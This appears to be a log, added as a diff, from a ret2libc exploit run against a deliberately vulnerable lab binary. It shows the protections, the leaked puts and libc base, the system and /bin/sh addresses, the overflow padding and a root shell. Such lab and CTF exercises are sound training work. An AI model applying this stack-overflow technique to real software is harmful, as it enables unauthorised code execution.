@@ -1,0 +1,37 @@
+Warning: _curses.error: setupterm: could not find terminfo database
+
+Terminal features will not be available.  Consider setting TERM variable to your current terminal name (or xterm).
+
+====================================================================
+[6/6] ret2libc3 —— 泄露 libc 基址后 ret2libc
+====================================================================
+[*] 目标二进制 : /lab/targets/ret2libc3
+[*] 保护情况   : RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+[*] 有 system   : False
+[*] 有 /bin/sh  : False
+[*] puts@plt    = 0x08049050
+[*] puts@got    = 0x0804c008
+[*] main        = 0x080491cf
+[*] ebp - s     = 0x0000006c，填充 112 字节
+[*] 靶机 libc   : /lib/i386-linux-gnu/libc.so.6  (puts 偏移 = 0x00074ed0)
+[x] Starting local process '/lab/targets/ret2libc3'
+[+] Starting local process '/lab/targets/ret2libc3': pid 164
+[*] 尝试次数     = 1
+[*] leaked puts  = 0xf7d0eed0
+[*] libc_base    = 0xf7c9a000
+[*] system       = 0xf7ce6920
+[*] /bin/sh      = 0xf7e4ffaa
+����
+[*] leak_helper
+No system(), no /bin/sh. You have to leak libc first.
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA i��ﾭު���
+=== PWNED ===
+uid=0(root) gid=0(root) groups=0(root)
+/lab/exp
+
+[*] Stopped process '/lab/targets/ret2libc3' (pid 164)
+[exit=0] exp_ret2libc3
